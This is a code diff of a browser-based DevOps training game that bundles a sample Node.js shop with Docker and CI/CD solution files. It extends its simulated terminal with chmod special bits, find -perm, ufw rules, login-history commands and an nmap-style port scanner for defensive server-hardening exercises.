@@ -2462,6 +2462,14 @@ body input[type="text"]:focus,body input[type="search"]:focus,body input:not([ty
 .ac-jskip{margin:6px 0 0;font-size:12px;color:#64748b}
 .ac-pipe-tip{background:#eef2ff;border:1px solid #c7d2fe;border-radius:8px;padding:8px 12px}
 
+/* exercises: the security section */
+.ex-sec-head{margin:28px 0 12px}
+.ex-sec-head h2{margin:0 0 6px;font-size:20px}
+.ex-sec-head p{margin:0 0 8px;max-width:80ch}
+.ex-sec-rule{background:#fef2f2;border:1px solid #fecaca;color:#7f1d1d;border-radius:8px;padding:8px 12px;font-size:14px}
+.ac-stage-n.sec{background:#7f1d1d;color:#fff}
+.ex-card.sec{border-top:3px solid #b91c1c}
+
 </style>
 </head>
 <body>
@@ -2536,7 +2544,7 @@ body input[type="text"]:focus,body input[type="search"]:focus,body input:not([ty
 <div class="overlay" id="overlay" hidden></div>
 <div class="toast" id="toast" hidden></div>
 <canvas id="confetti" aria-hidden="true"></canvas>
-<footer class="build-stamp">DevOps Quest · build 2026-12-12 22:22</footer>
+<footer class="build-stamp">DevOps Quest · build 2026-12-14 21:49</footer>
 
 <script>
 const PG_FILES = {"starter": {".gitignore": "node_modules/\n.env\n*.log\n.DS_Store\n", "README.md": "# 🐱 CatShop Mini\n\nA tiny web shop with **zero dependencies**. It's your practice project for the DevOps Quest 🧪 Playground.\n\n## Run it\n\n```bash\nnpm test     # 4 tests, uses Node's built-in test runner\nnpm start    # http://localhost:3000\n```\n\n| Route        | What it does                                                            |\n|--------------|-------------------------------------------------------------------------|\n| `/`          | The shop page                                                           |\n| `/api/toys`  | The toys as JSON                                                        |\n| `/health`    | `{\"status\":\"ok\",\"version\":\"...\"}`, used by health checks and the Playground |\n\nSettings come from environment variables:\n\n- `PORT` (default `3000`): cloud platforms set this for you.\n- `APP_VERSION` (default `dev`): your pipeline should set this to the Git commit SHA.\n\n## Your mission\n\nThere's no Dockerfile and no pipeline yet. That's your job:\n\n1. Push this to a **public** GitHub repo.\n2. Write a `Dockerfile` (non-root user, `APP_VERSION` build arg).\n3. Add GitHub Actions CI: run the tests on every push and pull request.\n4. Build and push an image tagged with the commit SHA.\n5. Deploy it to the cloud automatically on every push to `main`.\n6. Prove it: `/health` on your live URL shows the latest commit SHA.\n\nThe Playground checks your work for real, using the GitHub API and your live URL.\n", "package-lock.json": "{\n  \"name\": \"catshop-mini\",\n  \"version\": \"1.0.0\",\n  \"lockfileVersion\": 3,\n  \"requires\": true,\n  \"packages\": {\n    \"\": {\n      \"name\": \"catshop-mini\",\n      \"version\": \"1.0.0\",\n      \"license\": \"MIT\",\n      \"engines\": {\n        \"node\": \">=20\"\n      }\n    }\n  }\n}\n", "package.json": "{\n  \"name\": \"catshop-mini\",\n  \"version\": \"1.0.0\",\n  \"description\": \"A tiny web shop to practise CI/CD from scratch to the cloud\",\n  \"main\": \"server.js\",\n  \"private\": true,\n  \"scripts\": {\n    \"start\": \"node server.js\",\n    \"test\": \"node --test\"\n  },\n  \"engines\": {\n    \"node\": \">=20\"\n  },\n  \"license\": \"MIT\"\n}\n", "server.js": "// CatShop Mini: a tiny web shop with zero dependencies (Node.js 20+).\n// Your Playground mission: take this from your laptop to a live URL with CI/CD.\nconst http = require(\"node:http\");\n\nconst VERSION = process.env.APP_VERSION || \"dev\"; // CI will set this to the Git commit SHA\nconst STARTED = Date.now();\n\nconst TOYS = [\n  { id: 1, name: \"Laser Pointer 3000\", price: 9.99, emoji: \"🔴\" },\n  { id: 2, name: \"Feather Wand\", price: 6.5, emoji: \"🪶\" },\n  { id: 3, name: \"Cardboard Castle\", price: 24.0, emoji: \"🏰\" },\n  { id: 4, name: \"Catnip Mouse\", price: 4.25, emoji: \"🐭\" }\n];\n\nfunction send(res, status, body, type, extra = {}) {\n  res.writeHead(status, { \"Content-Type\": type, \"Cache-Control\": \"no-store\", ...extra });\n  res.end(body);\n}\n\nfunction page() {\n  const items = TOYS.map(t => `<li><span>${t.emoji}<\/span> ${t.name} <b>$${t.price.toFixed(2)}<\/b><\/li>`).join(\"\");\n  return `<!doctype html><html lang=\"en\"><head><meta charset=\"utf-8\"><meta name=\"viewport\" content=\"width=device-width,initial-scale=1\">\n<title>CatShop Mini<\/title><style>body{font-family:system-ui,sans-serif;max-width:560px;margin:40px auto;padding:0 16px;background:#fff8e6;color:#1f2547}\nh1{font-size:2.4rem;margin:0}ul{list-style:none;padding:0}li{background:#fff;border:3px solid #1f2547;border-radius:14px;padding:12px 16px;margin:10px 0;display:flex;gap:10px;align-items:center}\nli b{margin-left:auto}small{color:#5a6194}<\/style><\/head><body>\n<h1>🐱 CatShop Mini<\/h1><p>Toys your cat will ignore in favour of the box.<\/p><ul>${items}<\/ul>\n<small>version <code>${VERSION}<\/code><\/small><\/body><\/html>`;\n}\n\nfunction handler(req, res) {\n  const url = new URL(req.url, \"http://localhost\");\n  if (req.method !== \"GET\" && req.method !== \"HEAD\") return send(res, 405, \"Method not allowed\", \"text/plain\");\n  if (url.pathname === \"/health\") {\n    // CORS is open on /health so the DevOps Quest Playground can check that your app is live.\n    return send(res, 200, JSON.stringify({ status: \"ok\", app: \"catshop-mini\", version: VERSION, uptime: Math.round((Date.now() - STARTED) / 1000) }),\n      \"application/json\", { \"Access-Control-Allow-Origin\": \"*\" });\n  }\n  if (url.pathname === \"/api/toys\") return send(res, 200, JSON.stringify(TOYS), \"application/json\");\n  if (url.pathname === \"/\") return send(res, 200, page(), \"text/html; charset=utf-8\");\n  return send(res, 404, \"Not found\", \"text/plain\");\n}\n\nfunction createServer() {\n  return http.createServer(handler);\n}\n\nif (require.main === module) {\n  const port = Number(process.env.PORT) || 3000; // clouds tell you the port with $PORT\n  const server = createServer().listen(port, () => console.log(`CatShop Mini ${VERSION} listening on :${port}`));\n  // Clouds stop containers with SIGTERM: finish open requests, then exit.\n  process.on(\"SIGTERM\", () => server.close(() => process.exit(0)));\n}\n\nmodule.exports = { createServer, TOYS };\n", "test/server.test.js": "const { test, before, after } = require(\"node:test\");\nconst assert = require(\"node:assert/strict\");\nconst { createServer, TOYS } = require(\"../server\");\n\nlet server, base;\nbefore(async () => {\n  server = createServer();\n  await new Promise(r => server.listen(0, r));\n  base = `http://127.0.0.1:${server.address().port}`;\n});\nafter(() => server.close());\n\ntest(\"GET /health says ok\", async () => {\n  const res = await fetch(base + \"/health\");\n  assert.equal(res.status, 200);\n  const body = await res.json();\n  assert.equal(body.status, \"ok\");\n  assert.equal(body.app, \"catshop-mini\");\n});\n\ntest(\"GET /api/toys lists every toy\", async () => {\n  const res = await fetch(base + \"/api/toys\");\n  assert.equal(res.status, 200);\n  assert.deepEqual(await res.json(), TOYS);\n});\n\ntest(\"GET / shows the shop\", async () => {\n  const html = await (await fetch(base + \"/\")).text();\n  assert.match(html, /CatShop Mini/);\n});\n\ntest(\"unknown pages return 404\", async () => {\n  const res = await fetch(base + \"/nope\");\n  assert.equal(res.status, 404);\n});\n"}, "solution": {".dockerignore": "node_modules\nnpm-debug.log\n.git\n.github\n.env\ntest\nDockerfile\nREADME.md\n", ".github/workflows/ci-cd-cloudrun.yml": "# Route B: GitHub Actions → Artifact Registry → Google Cloud Run\n# Keyless: GitHub's OIDC token is swapped for short-lived Google credentials (Workload Identity Federation).\n# Repo variables needed (Settings → Secrets and variables → Actions → Variables):\n#   GCP_PROJECT_ID, GCP_REGION (e.g. us-central1), GCP_WIF_PROVIDER, GCP_SERVICE_ACCOUNT\nname: ci-cd\n\non:\n  push:\n    branches: [main]\n  pull_request:\n\npermissions:\n  contents: read\n\nconcurrency:\n  group: deploy-${{ github.ref }}\n  cancel-in-progress: false\n\nenv:\n  SERVICE: catshop-mini\n  IMAGE: ${{ vars.GCP_REGION }}-docker.pkg.dev/${{ vars.GCP_PROJECT_ID }}/catshop/catshop-mini\n\njobs:\n  test:\n    runs-on: ubuntu-latest\n    steps:\n      - uses: actions/checkout@v5\n      - uses: actions/setup-node@v5\n        with:\n          node-version: 22\n      - run: npm ci\n      - run: npm test\n\n  deploy:\n    needs: test\n    if: github.event_name == 'push' && github.ref == 'refs/heads/main'\n    runs-on: ubuntu-latest\n    environment: production\n    permissions:\n      contents: read\n      id-token: write          # needed to request the OIDC token\n    steps:\n      - uses: actions/checkout@v5\n      - uses: google-github-actions/auth@v2\n        with:\n          workload_identity_provider: ${{ vars.GCP_WIF_PROVIDER }}\n          service_account: ${{ vars.GCP_SERVICE_ACCOUNT }}\n      - uses: google-github-actions/setup-gcloud@v2\n      - name: Build and push the image\n        run: |\n          gcloud auth configure-docker ${{ vars.GCP_REGION }}-docker.pkg.dev --quiet\n          docker build --build-arg APP_VERSION=$GITHUB_SHA -t $IMAGE:$GITHUB_SHA .\n          docker push $IMAGE:$GITHUB_SHA\n      - id: run\n        uses: google-github-actions/deploy-cloudrun@v2\n        with:\n          service: ${{ env.SERVICE }}\n          region: ${{ vars.GCP_REGION }}\n          image: ${{ env.IMAGE }}:${{ github.sha }}\n          flags: --allow-unauthenticated --max-instances=2\n      - name: Smoke test\n        run: |\n          v=$(curl -fs \"${{ steps.run.outputs.url }}/health\" | jq -r .version)\n          echo \"live version: $v\"\n          test \"$v\" = \"$GITHUB_SHA\"\n", ".github/workflows/ci-cd-render.yml": "# Route A: GitHub Actions → GitHub Container Registry → Render (free web service)\n# Secrets needed (repo → Settings → Secrets and variables → Actions):\n#   RENDER_DEPLOY_HOOK_URL  the Deploy Hook URL from your Render service settings\n# Variables needed:\n#   LIVE_URL                e.g. https://catshop-mini.onrender.com\nname: ci-cd\n\non:\n  push:\n    branches: [main]\n  pull_request:\n\npermissions:\n  contents: read\n\nconcurrency:\n  group: deploy-${{ github.ref }}\n  cancel-in-progress: false\n\njobs:\n  test:\n    runs-on: ubuntu-latest\n    steps:\n      - uses: actions/checkout@v5\n      - uses: actions/setup-node@v5\n        with:\n          node-version: 22\n      - run: npm ci\n      - run: npm test\n\n  build:\n    needs: test\n    if: github.event_name == 'push' && github.ref == 'refs/heads/main'\n    runs-on: ubuntu-latest\n    permissions:\n      contents: read\n      packages: write          # push to ghcr.io with the built-in token\n    outputs:\n      image: ${{ steps.name.outputs.image }}\n    steps:\n      - uses: actions/checkout@v5\n      - id: name\n        run: echo \"image=ghcr.io/${GITHUB_REPOSITORY,,}\" >> \"$GITHUB_OUTPUT\"   # registry names must be lowercase\n      - uses: docker/setup-buildx-action@v3\n      - uses: docker/login-action@v3\n        with:\n          registry: ghcr.io\n          username: ${{ github.actor }}\n          password: ${{ secrets.GITHUB_TOKEN }}\n      - uses: docker/build-push-action@v6\n        with:\n          context: .\n          push: true\n          build-args: APP_VERSION=${{ github.sha }}\n          tags: |\n            ${{ steps.name.outputs.image }}:${{ github.sha }}\n            ${{ steps.name.outputs.image }}:latest\n\n  deploy:\n    needs: build\n    runs-on: ubuntu-latest\n    environment: production\n    steps:\n      - name: Tell Render to deploy this exact image\n        env:\n          HOOK: ${{ secrets.RENDER_DEPLOY_HOOK_URL }}\n          IMAGE: ${{ needs.build.outputs.image }}:${{ github.sha }}\n        run: |\n          ENCODED=$(jq -rn --arg v \"$IMAGE\" '$v|@uri')\n          curl --fail --silent --show-error -X POST \"${HOOK}&imgURL=${ENCODED}\"\n      - name: Smoke test (wait until the new version is live)\n        env:\n          URL: ${{ vars.LIVE_URL }}\n        run: |\n          for i in $(seq 1 40); do\n            v=$(curl -fs \"$URL/health\" | jq -r .version || true)\n            echo \"try $i: live version = ${v:-none}\"\n            [ \"$v\" = \"$GITHUB_SHA\" ] && echo \"✅ $GITHUB_SHA is live\" && exit 0\n            sleep 15\n          done\n          echo \"❌ new version never went live\" && exit 1\n", ".github/workflows/ci.yml": "# Mission 4: CI only. Run the tests on every push and every pull request.\nname: ci\n\non:\n  push:\n  pull_request:\n\npermissions:\n  contents: read\n\njobs:\n  test:\n    runs-on: ubuntu-latest\n    steps:\n      - uses: actions/checkout@v5\n      - uses: actions/setup-node@v5\n        with:\n          node-version: 22\n      - run: npm ci\n      - run: npm test\n      - name: Image builds too\n        run: docker build --build-arg APP_VERSION=$GITHUB_SHA -t catshop-mini:$GITHUB_SHA .\n", "Dockerfile": "# CatShop Mini: small, non-root, versioned image\nFROM node:22-alpine\n\nWORKDIR /app\nENV NODE_ENV=production\n\n# 1) dependencies first, so this layer stays cached when only code changes\nCOPY package.json package-lock.json ./\nRUN npm ci --omit=dev\n\n# 2) then the code\nCOPY server.js ./\n\n# CI passes the commit SHA: docker build --build-arg APP_VERSION=$GITHUB_SHA .\nARG APP_VERSION=dev\nENV APP_VERSION=$APP_VERSION\n\n# never run as root (the node image ships a \"node\" user)\nUSER node\nEXPOSE 3000\nHEALTHCHECK --interval=30s --timeout=3s CMD wget -qO- http://localhost:${PORT:-3000}/health || exit 1\nCMD [\"node\", \"server.js\"]\n", "gcp-setup.sh": "#!/usr/bin/env bash\n# One-time Google Cloud setup for Route B (run it in Cloud Shell: https://shell.cloud.google.com).\n# It creates: an Artifact Registry repo, a deployer service account, and a Workload Identity\n# pool that trusts ONLY your GitHub repo. No JSON keys are created.\nset -euo pipefail\n\nGITHUB_REPO=\"${1:?usage: ./gcp-setup.sh <github-owner>/<repo>}\"   # e.g. octocat/catshop-mini\nPROJECT_ID=\"$(gcloud config get-value project)\"\nREGION=\"${REGION:-us-central1}\"\nPROJECT_NUMBER=\"$(gcloud projects describe \"$PROJECT_ID\" --format='value(projectNumber)')\"\nSA=\"github-deployer@${PROJECT_ID}.iam.gserviceaccount.com\"\n\ngcloud services enable run.googleapis.com artifactregistry.googleapis.com iamcredentials.googleapis.com sts.googleapis.com\n\ngcloud artifacts repositories create catshop --repository-format=docker --location=\"$REGION\" || true\ngcloud iam service-accounts create github-deployer --display-name=\"GitHub Actions deployer\" || true\nfor role in roles/run.admin roles/artifactregistry.writer roles/iam.serviceAccountUser; do\n  gcloud projects add-iam-policy-binding \"$PROJECT_ID\" --member=\"serviceAccount:$SA\" --role=\"$role\" --condition=None >/dev/null\ndone\n\ngcloud iam workload-identity-pools create github --location=global --display-name=\"GitHub\" || true\ngcloud iam workload-identity-pools providers create-oidc github-provider \\\n  --location=global --workload-identity-pool=github \\\n  --issuer-uri=\"https://token.actions.githubusercontent.com\" \\\n  --attribute-mapping=\"google.subject=assertion.sub,attribute.repository=assertion.repository\" \\\n  --attribute-condition=\"assertion.repository=='${GITHUB_REPO}'\" || true\n\ngcloud iam service-accounts add-iam-policy-binding \"$SA\" --role=roles/iam.workloadIdentityUser \\\n  --member=\"principalSet://iam.googleapis.com/projects/${PROJECT_NUMBER}/locations/global/workloadIdentityPools/github/attribute.repository/${GITHUB_REPO}\"\n\ncat <<EOF\n\n✅ Done. Add these as GitHub repo VARIABLES (Settings → Secrets and variables → Actions → Variables):\n  GCP_PROJECT_ID      = ${PROJECT_ID}\n  GCP_REGION          = ${REGION}\n  GCP_SERVICE_ACCOUNT = ${SA}\n  GCP_WIF_PROVIDER    = projects/${PROJECT_NUMBER}/locations/global/workloadIdentityPools/github/providers/github-provider\n💡 Also set a budget alert: Billing → Budgets & alerts (e.g. \\$5/month).\nEOF\n"}};
@@ -2778,7 +2786,7 @@ const FS = Sim.fs = {
     return !!((n.m >> shift) & bit);
   }
 };
-Sim.modeStr = n => (n.t === "d" ? "d" : n.t === "l" ? "l" : "-") + [6, 3, 0].map(s => ((n.m >> s) & 4 ? "r" : "-") + ((n.m >> s) & 2 ? "w" : "-") + ((n.m >> s) & 1 ? "x" : "-")).join("");
+Sim.modeStr = n => (n.t === "d" ? "d" : n.t === "l" ? "l" : "-") + [6, 3, 0].map(s => { const sp = s === 6 ? n.m & 0o4000 : s === 3 ? n.m & 0o2000 : n.m & 0o1000, x = (n.m >> s) & 1; return ((n.m >> s) & 4 ? "r" : "-") + ((n.m >> s) & 2 ? "w" : "-") + (sp ? (s === 0 ? (x ? "t" : "T") : (x ? "s" : "S")) : x ? "x" : "-"); }).join("");
 
 /* ---------- hosts ---------- */
 Sim.host = (w, name) => w.hosts[name] || null;
@@ -3956,7 +3964,7 @@ Object.assign(Sim.cmds, {
   ln(x, a) { const [f, ops] = flags(a); if (!f.s) { x.error("ln: hard links aren't simulated; use ln -s"); return 1; } let [to, at] = ops; let p = Sim.resolvePath(x.f, at || Sim.basename(to)); if (FS.isDir(x.h, p) && !FS.get(x.h, p, false)?.to) p = Sim.norm(p + "/" + Sim.basename(to)); if (FS.get(x.h, p, false) && !f.f) { x.error(`ln: failed to create symbolic link '${at}': File exists`); return 1; } if (!FS.can(x.h, x.user, Sim.dirname(p), 2)) { x.error(`ln: failed to create symbolic link '${at}': Permission denied`); return 1; } FS.link(x.h, p, to.startsWith("/") ? to : to); Sim.onWrite && Sim.onWrite(x.w, x.h, p); },
   readlink(x, a) { const p = Sim.resolvePath(x.f, a.filter(s => !s.startsWith("-"))[0] || ""); const n = FS.get(x.h, p, false); if (n?.t === "l") x.print(a.includes("-f") ? FS.resolve(x.h, p) : n.to); else return 1; },
   chmod(x, a) {
-    const [f, ops] = flags(a.map(s => /^[ugoa]*[+-=][rwxX]+$/.test(s) ? "\0" + s : s));
+    const [f, ops] = flags(a.map(s => /^[ugoa]*[+-=][rwxXst]+$/.test(s) ? "\0" + s : s));
     const mode = (ops.shift() || "").replace("\0", "");
     if (!mode) { x.error("chmod: missing operand"); return 1; }
     for (const t of ops) {
@@ -4047,6 +4055,7 @@ Object.assign(Sim.cmds, {
       if (re && !re.test(Sim.basename(k))) continue;
       if (o["-type"] && ((o["-type"] === "f") !== (n.t === "f") || (o["-type"] === "d") !== (n.t === "d"))) continue;
       if (o["-user"] && n.o !== o["-user"]) continue;
+      if (o["-perm"] && !(Sim.permMatch && Sim.permMatch(n.m || 0, o["-perm"]))) continue;
       if (size) { const mult = { k: 1024, M: MB, G: GB, "": 512 }[size[3]]; const lim = Number(size[2]) * mult, s = FS.size(x.h, k); if (size[1] === "+" ? s <= lim : size[1] === "-" ? s >= lim : Math.ceil(s / mult) !== Number(size[2])) continue; }
       const shown = start === "." ? "." + k.slice(base.length) || "." : start.endsWith("/") ? start + k.slice(base.length + 1) : start + k.slice(base.length);
       if (o.del) { FS.rm(x.h, k); continue; }
@@ -4165,10 +4174,13 @@ const takeN = a => { const i = a.indexOf("-n"); if (i >= 0) return Number(a[i + 
 Sim.applyMode = (m, mode) => {
   if (/^[0-7]{3,4}$/.test(mode)) return parseInt(mode, 8);
   for (const part of mode.split(",")) {
-    const mm = part.match(/^([ugoa]*)([+\-=])([rwxX]*)$/); if (!mm) continue;
-    const who = mm[1] || "a", bits = { r: 4, w: 2, x: 1, X: 1 };
+    const mm = part.match(/^([ugoa]*)([+\-=])([rwxXst]*)$/); if (!mm) continue;
+    const who = mm[1] || "a", bits = { r: 4, w: 2, x: 1, X: 1, s: 0, t: 0 };
     let v = 0; for (const c of mm[3]) v |= bits[c];
     let mask = 0; for (const c of who) mask |= c === "u" ? v << 6 : c === "g" ? v << 3 : c === "o" ? v : (v << 6) | (v << 3) | v;
+    // s: setuid (u) / setgid (g); t: sticky
+    if (mm[3].includes("s")) { if (/[ua]/.test(who)) mask |= 0o4000; if (/[ga]/.test(who)) mask |= 0o2000; }
+    if (mm[3].includes("t")) mask |= 0o1000;
     if (mm[2] === "+") m |= mask; else if (mm[2] === "-") m &= ~mask; else { let clear = 0; for (const c of who) clear |= c === "u" ? 0o700 : c === "g" ? 0o070 : c === "o" ? 0o007 : 0o777; m = (m & ~clear) | mask; }
   }
   return m;
@@ -9959,6 +9971,309 @@ K.forbid = (subj, verb, res, ns, name) => { const [r0, sub] = res.split("/"); co
   };
 }
 
+/* ===================== Academy simulator: security tools =====================
+   nmap (scan your own servers: which ports answer, which are filtered, which software answers),
+   last / lastb / who (who logged in, who failed, who is on right now: read from auth.log and live sessions),
+   ufw extras (deny a whole IP, insert a rule at the top, numbered status: rule ORDER matters, first match wins),
+   find -perm (world-writable files, SUID files), and fake "binaries" (a crypto-miner and a backdoor) for the
+   security exercises, so an intruder's cron job can really start them again after you kill them. */
+
+/* ---------- ufw: deny from an IP, insert at a position, numbered status ---------- */
+Sim.fw.allows = (h, port, srcIp) => {
+  if (!h.ufw.on) return true;
+  const rules = h.ufw.rules.filter(r => (r.ports.includes(String(port)) || r.ports.includes("any")) && (r.from === "any" || Net.inCidr(srcIp || "", r.from)));
+  if (rules.length) return rules[0].action !== "deny" && rules[0].action !== "reject";
+  return h.ufw.in === "allow";
+};
+{
+  const ufw0 = Sim.cmds.ufw;
+  Sim.cmds.ufw = (x, a) => {
+    const h = x.h;
+    if (a[0] === "status" && a[1] === "numbered") {
+      if (!x.root) Sim.die(1, "ERROR: You need to be root to run this script");
+      if (!h.ufw.on) { x.print("Status: inactive"); return 0; }
+      x.print("Status: active\n\n" + Sim.table([["    ", "To", "Action", "From"], ["    ", "--", "------", "----"], ...h.ufw.rules.map((r, i) => [`[${String(i + 1).padStart(2)}]`, r.label, r.action.toUpperCase() + " IN", r.from === "any" ? "Anywhere" : r.from])]));
+      return 0;
+    }
+    let at = 0, args = a;
+    if (a[0] === "insert") { at = Number(a[1]); args = a.slice(2); if (!at || at < 1) { x.error("ERROR: Invalid position '" + (a[1] || "") + "'"); return 1; } if (at > h.ufw.rules.length + 1 && h.ufw.rules.length) { x.error(`ERROR: Invalid position '${at}'`); return 1; } }
+    const place = r => { if (at) h.ufw.rules.splice(at - 1, 0, r); else h.ufw.rules.push(r); };
+    // "ufw deny from 203.0.113.66": every port, from that address
+    if (["allow", "deny", "reject", "limit"].includes(args[0]) && args[1] === "from" && !args.includes("port")) {
+      if (!x.root) Sim.die(1, "ERROR: You need to be root to run this script");
+      const from = args[2]; if (!from || !/^\d+\.\d+\.\d+\.\d+(\/\d+)?$/.test(from)) { x.error(`ERROR: Bad source address`); return 1; }
+      const have = h.ufw.rules.findIndex(q => q.action === args[0] && q.from === from && q.ports.includes("any"));
+      if (have >= 0) { x.print(at ? "Skipping inserting existing rule" : "Skipping adding existing rule"); if (at && have + 1 !== at) x.print(C.dim(`[sim] It already exists as rule ${have + 1}, so it wasn't moved. Delete it first (sudo ufw delete ${have + 1}), then insert it again.`)); return 0; }
+      place({ action: args[0], ports: ["any"], label: "Anywhere", from });
+      x.print(at ? "Rule inserted" : h.ufw.on ? "Rule added" : "Rules updated"); return 0;
+    }
+    // "ufw delete deny from 203.0.113.66"
+    if (a[0] === "delete" && ["allow", "deny", "reject", "limit"].includes(a[1]) && a[2] === "from" && !a.includes("port")) {
+      if (!x.root) Sim.die(1, "ERROR: You need to be root to run this script");
+      const i = h.ufw.rules.findIndex(q => q.action === a[1] && q.from === a[3] && q.ports.includes("any"));
+      if (i < 0) { x.print("Could not delete non-existent rule"); return 1; }
+      h.ufw.rules.splice(i, 1); x.print("Rule deleted"); return 0;
+    }
+    if (at) {
+      const n0 = h.ufw.rules.length, code = ufw0(x, args);
+      if (h.ufw.rules.length > n0) { const r = h.ufw.rules.pop(); h.ufw.rules.splice(at - 1, 0, r); }
+      return code;
+    }
+    return ufw0(x, a);
+  };
+}
+
+/* ---------- find -perm ---------- */
+// -perm MODE (exactly), -perm -MODE (all these bits), -perm /MODE (any of these bits); MODE is octal (002, 4000) or symbolic (o+w, u+s)
+Sim.permMatch = (m, spec) => {
+  const kind = spec[0] === "-" ? "all" : spec[0] === "/" || spec[0] === "+" ? "any" : "exact";
+  const s = kind === "exact" ? spec : spec.slice(1);
+  let bits = 0;
+  if (/^[0-7]+$/.test(s)) bits = parseInt(s, 8);
+  else for (const part of s.split(",")) {
+    const pm = part.match(/^([ugoa]*)[+=]([rwxst]+)$/); if (!pm) return false;
+    const who = pm[1] || "a", what = pm[2];
+    const per = { r: 4, w: 2, x: 1 };
+    for (const c of what) {
+      if (c === "s") { if (/[ua]/.test(who)) bits |= 0o4000; if (/[ga]/.test(who)) bits |= 0o2000; continue; }
+      if (c === "t") { bits |= 0o1000; continue; }
+      if (/[ua]/.test(who)) bits |= per[c] << 6; if (/[ga]/.test(who)) bits |= per[c] << 3; if (/[oa]/.test(who)) bits |= per[c];
+    }
+  }
+  const mode = m & 0o7777;
+  return kind === "all" ? (mode & bits) === bits : kind === "any" ? (bits === 0 || (mode & bits) !== 0) : mode === bits;
+};
+
+/* ---------- last / lastb / who ---------- */
+{
+  const authLines = h => (FS.read(h, "/var/log/auth.log") || "").split("\n").filter(Boolean);
+  const when = l => l.slice(0, 15);
+  const day = s => { const m = s.match(/^(\w{3})\s+(\d+)\s+(\d\d:\d\d)/); if (!m) return s; const d = new Date(Date.UTC(2026, ["Jan", "Feb", "Mar", "Apr", "May", "Jun", "Jul", "Aug", "Sep", "Oct", "Nov", "Dec"].indexOf(m[1]), Number(m[2]))); return `${["Sun", "Mon", "Tue", "Wed", "Thu", "Fri", "Sat"][d.getUTCDay()]} ${m[1]} ${m[2].padStart(2)} ${m[3]}`; };
+  const sessions = (w, h) => h.procs.map(p => { const m = /^sshd: (\S+)@(pts\/\d+)/.exec(p.cmd || ""); return m ? { user: m[1], tty: m[2], from: p.from || "", t: p.since || "" } : null; }).filter(Boolean);
+  Object.assign(Sim.cmds, {
+    last(x, a) {
+      const h = x.h, [f, ops] = flags(a, "n:"); const n = Number(f.n || (a.find(v => /^-\d+$/.test(v)) || "").slice(1)) || 0;
+      let rows = authLines(h).map(l => { const m = /sshd\[\d+\]: Accepted \w+ for (\S+) from (\S+)/.exec(l); return m ? { user: m[1], from: m[2], t: when(l) } : null; }).filter(Boolean).reverse();
+      const live = new Set(sessions(x.w, h).map(s => s.user + "@" + s.from));
+      if (ops[0]) rows = rows.filter(r => r.user === ops[0]);
+      if (n) rows = rows.slice(0, n);
+      rows.forEach((r, i) => x.print(`${r.user.padEnd(9)}pts/${String(i % 4).padEnd(7)}${r.from.padEnd(17)}${day(r.t)}   ${live.has(r.user + "@" + r.from) ? "still logged in" : "gone - no logout"}`));
+      x.print(`\nwtmp begins ${day(authLines(h)[0] || "Dec  1 00:00:01")}:01 2026`); return 0;
+    },
+    lastb(x, a) {
+      if (!x.root) { x.error("lastb: cannot open /var/log/btmp: Permission denied"); return 1; }
+      const h = x.h, [f, ops] = flags(a, "n:"); const n = Number(f.n || (a.find(v => /^-\d+$/.test(v)) || "").slice(1)) || 0;
+      let rows = authLines(h).map(l => { const m = /sshd\[\d+\]: Failed password for (?:invalid user )?(\S+) from (\S+)/.exec(l); return m ? { user: m[1], from: m[2], t: when(l) } : null; }).filter(Boolean).reverse();
+      if (ops[0]) rows = rows.filter(r => r.user === ops[0]);
+      if (n) rows = rows.slice(0, n);
+      rows.forEach(r => x.print(`${r.user.slice(0, 8).padEnd(9)}ssh:notty    ${r.from.padEnd(17)}${day(r.t)} - ${day(r.t).slice(-5)}  (00:00)`));
+      x.print(`\nbtmp begins ${day(authLines(h)[0] || "Dec  1 00:00:01")}:01 2026`); return 0;
+    },
+    who(x, a) {
+      const h = x.h; const me = { user: x.user, tty: "pts/0", from: h.kind === "laptop" ? "" : "198.51.100.7", t: "2026-12-02 09:12" };
+      const rows = [me, ...sessions(x.w, h).filter(s => s.user !== x.user)];
+      rows.forEach(r => x.print(`${r.user.padEnd(9)}${r.tty.padEnd(13)}${r.t || "2026-12-02 03:41"}${r.from ? ` (${r.from})` : ""}`)); return 0;
+    }
+  });
+  Sim.cmds.w = (x, a) => { x.print(" 09:12:31 up 14 days,  2:03,  " + (1 + sessions(x.w, x.h).length) + " users,  load average: " + (x.h.procs.some(p => p.cpu > 50) ? "1.02, 0.98, 0.95" : "0.03, 0.05, 0.01") + "\nUSER     TTY      FROM             LOGIN@   IDLE   WHAT"); x.print(`${x.user.padEnd(9)}pts/0    ${(x.h.kind === "laptop" ? "-" : "198.51.100.7").padEnd(17)}09:12    0.00s  w`); sessions(x.w, x.h).filter(s => s.user !== x.user).forEach(s => x.print(`${s.user.slice(0, 8).padEnd(9)}${s.tty.padEnd(9)}${s.from.padEnd(17)}03:41    5:31m  -bash`)); return 0; };
+}
+
+/* ---------- nmap ---------- */
+{
+  const SVC = { 21: "ftp", 22: "ssh", 23: "telnet", 25: "smtp", 53: "domain", 80: "http", 110: "pop3", 111: "rpcbind", 143: "imap", 443: "https", 445: "microsoft-ds", 873: "rsync", 2049: "nfs", 2375: "docker", 3000: "ppp", 3100: "unknown", 3306: "mysql", 3389: "ms-wbt-server", 4444: "krb524", 5000: "upnp", 5432: "postgresql", 5900: "vnc", 6379: "redis", 6443: "sun-sr-https", 8000: "http-alt", 8080: "http-proxy", 8443: "https-alt", 9090: "zeus-admin", 9093: "copycat", 9100: "jetdirect", 9200: "wap-wsp", 10250: "unknown", 11211: "memcache", 27017: "mongod", 31337: "Elite" };
+  // nmap's default scan is the 1,000 most common ports: all of these are in that list
+  const TOP = new Set([...Object.keys(SVC).map(Number), 8888, 9000, 1433, 1521, 5672, 15672, 9091]);
+  const banner = l => {
+    const p = l.proc || {}, cmd = p.cmd || "";
+    if (p.banner) return p.banner;
+    if (/sshd/.test(cmd)) return { svc: "ssh", ver: "OpenSSH 9.6p1 Ubuntu 3ubuntu13.5 (Ubuntu Linux; protocol 2.0)" };
+    if (/nginx/.test(cmd)) return { svc: l.port === 443 ? "ssl/http" : "http", ver: "nginx 1.24.0 (Ubuntu)" };
+    if (/caddy/.test(cmd)) return { svc: l.port === 443 ? "ssl/http" : "http", ver: "Caddy httpd" };
+    if (/postgres/.test(cmd)) return { svc: "postgresql", ver: "PostgreSQL DB 16.3 - 16.6" };
+    if (/redis/.test(cmd)) return { svc: "redis", ver: "Redis key-value store 7.0.15" };
+    if (/node|npm/.test(cmd)) return { svc: "http", ver: "Node.js Express framework" };
+    if (/docker-proxy/.test(cmd)) return { svc: SVC[l.port] || "unknown", ver: "" };
+    return { svc: SVC[l.port] || "unknown", ver: "" };
+  };
